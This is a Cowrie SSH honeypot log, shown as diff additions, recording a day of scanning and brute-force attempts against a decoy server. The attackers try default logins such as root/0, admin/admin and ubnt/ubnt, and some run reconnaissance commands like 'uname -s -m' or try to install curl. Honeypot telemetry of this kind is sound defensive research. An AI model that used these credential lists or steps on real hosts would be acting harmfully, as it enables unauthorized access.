+2023-11-03T12:07:45.808764Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256@libssh.org' key alg=b'ecdsa-sha2-nistp256'
+2023-11-03T12:07:45.808857Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:07:45.808949Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:07:45.872494Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T12:07:45.872724Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T12:07:45.935561Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'' trying auth b'none'
+2023-11-03T12:07:49.744152Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T12:07:49.744354Z [HoneyPotSSHTransport,616,64.62.197.180] Connection lost after 3 seconds
+2023-11-03T12:08:46.348223Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 45.79.172.21:10088 (172.31.40.191:22) [session: f5f74734ba6f]
+2023-11-03T12:08:46.348954Z [HoneyPotSSHTransport,617,45.79.172.21] Remote SSH version: SSH-2.0-Go
+2023-11-03T12:08:46.378618Z [HoneyPotSSHTransport,617,45.79.172.21] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-03T12:08:46.379515Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ssh-rsa'
+2023-11-03T12:08:46.379604Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.379688Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.411228Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T12:08:46.411544Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T12:08:46.411661Z [HoneyPotSSHTransport,617,45.79.172.21] Connection lost after 0 seconds
+2023-11-03T12:08:46.440145Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 45.79.172.21:10090 (172.31.40.191:22) [session: 55528b540be3]
+2023-11-03T12:08:46.440776Z [HoneyPotSSHTransport,618,45.79.172.21] Remote SSH version: SSH-2.0-Go
+2023-11-03T12:08:46.470279Z [HoneyPotSSHTransport,618,45.79.172.21] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-03T12:08:46.471144Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-03T12:08:46.471238Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.471321Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.501574Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T12:08:46.501897Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T12:08:46.502040Z [HoneyPotSSHTransport,618,45.79.172.21] Connection lost after 0 seconds
+2023-11-03T12:08:46.531236Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 45.79.172.21:10102 (172.31.40.191:22) [session: 8845931dccee]
+2023-11-03T12:08:46.531803Z [HoneyPotSSHTransport,619,45.79.172.21] Remote SSH version: SSH-2.0-Go
+2023-11-03T12:08:46.561655Z [HoneyPotSSHTransport,619,45.79.172.21] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-03T12:08:46.562484Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ssh-ed25519'
+2023-11-03T12:08:46.562579Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.562666Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T12:08:46.593069Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T12:08:46.593388Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T12:08:46.593498Z [HoneyPotSSHTransport,619,45.79.172.21] Connection lost after 0 seconds
+2023-11-03T13:40:34.947734Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 165.232.188.209:36890 (172.31.40.191:22) [session: f86a9e2226e8]
+2023-11-03T13:40:34.948552Z [HoneyPotSSHTransport,620,165.232.188.209] Remote SSH version: SSH-2.0-Go
+2023-11-03T13:40:35.186341Z [HoneyPotSSHTransport,620,165.232.188.209] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-03T13:40:35.187462Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-03T13:40:35.187569Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T13:40:35.187659Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T13:40:35.435795Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T13:40:35.436248Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T13:40:35.671012Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'none'
+2023-11-03T13:40:35.909508Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'password'
+2023-11-03T13:40:35.909874Z [HoneyPotSSHTransport,620,165.232.188.209] Could not read etc/userdb.txt, default database activated
+2023-11-03T13:40:35.910045Z [HoneyPotSSHTransport,620,165.232.188.209] login attempt [b'root'/b'0'] succeeded
+2023-11-03T13:40:35.910544Z [HoneyPotSSHTransport,620,165.232.188.209] Initialized emulated server as architecture: linux-x64-lsb
+2023-11-03T13:40:35.910912Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' authenticated with b'password'
+2023-11-03T13:40:35.911128Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-connection'
+2023-11-03T13:40:36.150019Z [cowrie.ssh.connection.CowrieSSHConnection#debug] got channel b'session' request
+2023-11-03T13:40:36.150307Z [cowrie.ssh.session.HoneyPotSSHSession#info] channel open
+2023-11-03T13:40:36.452777Z [twisted.conch.ssh.session#info] Executing command "b'apt update && apt install curl -y'"
+2023-11-03T13:40:36.453743Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,620,165.232.188.209] CMD: apt update && apt install curl -y
+2023-11-03T13:40:36.454445Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,620,165.232.188.209] Can't find command apt
+2023-11-03T13:40:36.454547Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,620,165.232.188.209] Command not found: apt update
+2023-11-03T13:40:36.455179Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T13:40:36.455289Z [cowrie.ssh.connection.CowrieSSHConnection#debug] sending request b'exit-status'
+2023-11-03T13:40:36.455427Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 0
+2023-11-03T13:40:36.455826Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,620,165.232.188.209] Can't find command apt
+2023-11-03T13:40:36.455928Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,620,165.232.188.209] Command not found: apt install curl -y
+2023-11-03T13:40:36.456433Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T13:40:36.695344Z [cowrie.ssh.session.HoneyPotSSHSession#info] remote close
+2023-11-03T13:40:36.695786Z [HoneyPotSSHTransport,620,165.232.188.209] Closing TTY Log: var/lib/cowrie/tty/f16f210eb82afaec76651aa213471f4030e86a10c6fd2540f566adab4d6ff729 after 0 seconds
+2023-11-03T13:40:36.696627Z [HoneyPotSSHTransport,620,165.232.188.209] avatar root logging out
+2023-11-03T13:40:36.696736Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T13:40:36.696821Z [HoneyPotSSHTransport,620,165.232.188.209] Connection lost after 1 seconds
+2023-11-03T13:54:11.690293Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 201.172.171.117:36723 (172.31.40.191:22) [session: 651cc764bb25]
+2023-11-03T13:54:15.999424Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T13:54:15.999640Z [HoneyPotSSHTransport,621,201.172.171.117] Connection lost after 4 seconds
+2023-11-03T13:54:18.828931Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 201.172.171.117:36879 (172.31.40.191:22) [session: fe69412a6b0f]
+2023-11-03T13:54:18.829667Z [HoneyPotSSHTransport,622,201.172.171.117] Remote SSH version: SSH-2.0-Go
+2023-11-03T13:54:49.065713Z [HoneyPotSSHTransport,622,201.172.171.117] SSH client hassh fingerprint: 98f63c4d9c87edbd97ed4747fa031019
+2023-11-03T13:54:49.066844Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-03T13:54:49.066947Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T13:54:49.067033Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-03T13:54:49.622815Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T13:54:49.623194Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T13:54:49.956726Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'none'
+2023-11-03T13:54:50.281236Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'password'
+2023-11-03T13:54:50.281582Z [HoneyPotSSHTransport,622,201.172.171.117] Could not read etc/userdb.txt, default database activated
+2023-11-03T13:54:50.281741Z [HoneyPotSSHTransport,622,201.172.171.117] login attempt [b'root'/b'\xef\xbb\xbf---fuck_you----'] succeeded
+2023-11-03T13:54:50.282204Z [HoneyPotSSHTransport,622,201.172.171.117] Initialized emulated server as architecture: linux-x64-lsb
+2023-11-03T13:54:50.282510Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' authenticated with b'password'
+2023-11-03T13:54:50.282686Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-connection'
+2023-11-03T13:54:50.773168Z [cowrie.ssh.connection.CowrieSSHConnection#debug] got channel b'session' request
+2023-11-03T13:54:50.773466Z [cowrie.ssh.session.HoneyPotSSHSession#info] channel open
+2023-11-03T13:54:51.191831Z [twisted.conch.ssh.session#info] Executing command "b'uname -s -m'"
+2023-11-03T13:54:51.192814Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,622,201.172.171.117] CMD: uname -s -m
+2023-11-03T13:54:51.193275Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,622,201.172.171.117] Command found: uname -s -m
+2023-11-03T13:54:51.193602Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-03T13:54:51.193704Z [cowrie.ssh.connection.CowrieSSHConnection#debug] sending request b'exit-status'
+2023-11-03T13:54:51.193831Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 0
+2023-11-03T13:54:51.575761Z [cowrie.ssh.session.HoneyPotSSHSession#info] remote close
+2023-11-03T13:54:51.576226Z [HoneyPotSSHTransport,622,201.172.171.117] Closing TTY Log: var/lib/cowrie/tty/6fa4c8ac58e7a1d947dc3250c39d1e27958f012e68061d8de0a7b70e3a65b906 after 0 seconds
+2023-11-03T13:54:51.576994Z [HoneyPotSSHTransport,622,201.172.171.117] avatar root logging out
+2023-11-03T13:54:51.577102Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T13:54:51.577183Z [HoneyPotSSHTransport,622,201.172.171.117] Connection lost after 32 seconds
+2023-11-03T14:18:46.207035Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 86.135.231.112:33657 (172.31.40.191:22) [session: 3a3d5a3412b3]
+2023-11-03T14:18:46.300850Z [HoneyPotSSHTransport,623,86.135.231.112] Remote SSH version: SSH-2.0-OpenSSH_6.0p1 Debian-4+deb7u2
+2023-11-03T14:18:46.393304Z [HoneyPotSSHTransport,623,86.135.231.112] SSH client hassh fingerprint: 9d31b8e6c87f893d077ca6526f7c710b
+2023-11-03T14:18:46.394124Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2023-11-03T14:18:46.394230Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T14:18:46.394332Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T14:18:46.843722Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T14:18:46.976489Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T14:18:47.195668Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'password'
+2023-11-03T14:18:47.196046Z [HoneyPotSSHTransport,623,86.135.231.112] Could not read etc/userdb.txt, default database activated
+2023-11-03T14:18:47.196265Z [HoneyPotSSHTransport,623,86.135.231.112] login attempt [b'ubnt'/b'ubnt'] failed
+2023-11-03T14:18:47.205225Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T14:18:47.205336Z [HoneyPotSSHTransport,623,86.135.231.112] Connection lost after 0 seconds
+2023-11-03T14:18:48.198959Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' failed auth b'password'
+2023-11-03T14:18:48.199179Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T15:29:52.702733Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 141.98.11.116:65105 (172.31.40.191:22) [session: 4384ec7c9283]
+2023-11-03T15:29:52.815081Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T15:29:52.815225Z [HoneyPotSSHTransport,624,141.98.11.116] Connection lost after 0 seconds
+2023-11-03T16:09:54.722093Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 205.210.31.58:57910 (172.31.40.191:22) [session: aceddb418a95]
+2023-11-03T16:09:55.698492Z [HoneyPotSSHTransport,625,205.210.31.58] Remote SSH version: SSH-2.0-ZGrab ZGrab SSH Survey
+2023-11-03T16:09:56.571593Z [HoneyPotSSHTransport,625,205.210.31.58] SSH client hassh fingerprint: dd9bcf093c355da7000132131cb36fd0
+2023-11-03T16:09:56.572813Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group-exchange-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-03T16:09:56.572912Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-md5' b'none'
+2023-11-03T16:09:56.572996Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-md5' b'none'
+2023-11-03T16:09:57.852041Z [twisted.internet.defer#critical] Unhandled error in Deferred:
+2023-11-03T16:09:57.852221Z [twisted.internet.defer#critical] 
+	Traceback (most recent call last):
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/internet/base.py", line 703, in mainLoop
+	    self.runUntilCurrent()
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/internet/base.py", line 1088, in runUntilCurrent
+	    call.func(*call.args, **call.kw)
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/internet/defer.py", line 900, in callback
+	    self._startRunCallbacks(result)
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/internet/defer.py", line 1007, in _startRunCallbacks
+	    self._runCallbacks()
+	--- <exception caught here> ---
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/internet/defer.py", line 1101, in _runCallbacks
+	    current.result = callback(  # type: ignore[misc]
+	  File "/home/cowrie/cowrie/cowrie-env/lib/python3.10/site-packages/twisted/conch/ssh/userauth.py", line 248, in _ebBadAuth
+	    self.transport.sendPacket(
+	  File "/home/cowrie/cowrie/src/cowrie/ssh/transport.py", line 180, in sendPacket
+	    self.transport.write(encPacket)
+	builtins.AttributeError: 'NoneType' object has no attribute 'write'
+	
+2023-11-03T16:09:58.788321Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T16:09:58.788541Z [HoneyPotSSHTransport,625,205.210.31.58] Connection lost after 4 seconds
+2023-11-03T16:36:49.071071Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 104.152.52.89:49405 (172.31.40.191:22) [session: b177241155f6]
+2023-11-03T16:36:49.093480Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T16:36:49.093589Z [HoneyPotSSHTransport,626,104.152.52.89] Connection lost after 0 seconds
+2023-11-03T16:46:42.143440Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 195.43.6.66:46324 (172.31.40.191:22) [session: 72901305ec69]
+2023-11-03T16:46:48.399672Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T16:46:48.399881Z [HoneyPotSSHTransport,627,195.43.6.66] Connection lost after 6 seconds
+2023-11-03T17:18:07.786552Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 220.71.190.121:49829 (172.31.40.191:22) [session: 24a7f1d586b1]
+2023-11-03T17:18:08.014972Z [HoneyPotSSHTransport,628,220.71.190.121] Remote SSH version: SSH-2.0-OpenSSH_6.0p1 Debian-4+deb7u2
+2023-11-03T17:18:08.207575Z [HoneyPotSSHTransport,628,220.71.190.121] SSH client hassh fingerprint: 9d31b8e6c87f893d077ca6526f7c710b
+2023-11-03T17:18:08.208533Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2023-11-03T17:18:08.208637Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T17:18:08.208725Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T17:18:08.970955Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T17:18:09.196433Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:09.381332Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:09.381639Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:09.381806Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'admin'] failed
+2023-11-03T17:18:10.383556Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:10.383789Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:10.569040Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:10.787022Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:10.787320Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:10.787486Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'123456'] failed
+2023-11-03T17:18:11.789336Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:11.789567Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:12.121698Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:12.427378Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:12.427675Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:12.427849Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'Xpon@Olt9417#'] failed
+2023-11-03T17:18:13.429702Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:13.429934Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:13.615041Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:13.800595Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:13.800916Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:13.801091Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'AdmiN*123'] failed
+2023-11-03T17:18:14.803017Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:14.803239Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:15.077718Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:15.285884Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:15.286182Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:15.286372Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'admin1234'] failed
+2023-11-03T17:18:16.288209Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:16.288488Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:16.477436Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:16.662640Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:16.662975Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:16.663150Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'admin123!@#'] failed
+2023-11-03T17:18:17.664953Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:17.665209Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:17.850342Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:18.035332Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:18.036674Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:18.036845Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'password'] failed
+2023-11-03T17:18:19.038870Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:19.039097Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:19.278165Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:19.594418Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:19.594714Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:19.594879Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'7ujMko0admin'] failed
+2023-11-03T17:18:20.596721Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:20.596970Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:20.782055Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:20.969180Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-03T17:18:20.969491Z [HoneyPotSSHTransport,628,220.71.190.121] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:18:20.969667Z [HoneyPotSSHTransport,628,220.71.190.121] login attempt [b'admin'/b'ripcode!'] failed
+2023-11-03T17:18:21.971505Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-03T17:18:21.971739Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:18:22.247809Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:18:22.259193Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-03T17:18:22.259303Z [HoneyPotSSHTransport,628,220.71.190.121] Connection lost after 14 seconds
+2023-11-03T17:56:13.015925Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 211.197.45.55:53677 (172.31.40.191:22) [session: 702733ca3c96]
+2023-11-03T17:56:13.249238Z [HoneyPotSSHTransport,629,211.197.45.55] Remote SSH version: SSH-2.0-OpenSSH_6.0p1 Debian-4+deb7u2
+2023-11-03T17:56:13.430030Z [HoneyPotSSHTransport,629,211.197.45.55] SSH client hassh fingerprint: 9d31b8e6c87f893d077ca6526f7c710b
+2023-11-03T17:56:13.430943Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2023-11-03T17:56:13.431046Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T17:56:13.431134Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-03T17:56:14.091649Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-03T17:56:14.313065Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:56:15.253162Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'password'
+2023-11-03T17:56:15.253483Z [HoneyPotSSHTransport,629,211.197.45.55] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:56:15.253671Z [HoneyPotSSHTransport,629,211.197.45.55] login attempt [b'ubnt'/b'ubnt'] failed
+2023-11-03T17:56:16.255480Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' failed auth b'password'
+2023-11-03T17:56:16.255771Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:56:16.450183Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:56:16.850524Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'password'
+2023-11-03T17:56:16.850909Z [HoneyPotSSHTransport,629,211.197.45.55] Could not read etc/userdb.txt, default database activated
+2023-11-03T17:56:16.851079Z [HoneyPotSSHTransport,629,211.197.45.55] login attempt [b'ubnt'/b'password'] failed
+2023-11-03T17:56:17.852973Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' failed auth b'password'
+2023-11-03T17:56:17.853214Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-03T17:56:18.099826Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-03T17:56:18.283035Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'password'
+2023-11-03T17:56:18.283349Z [HoneyPotSSHTransport,629,211.197.45.55] Could not read etc/userdb.txt, default database activated
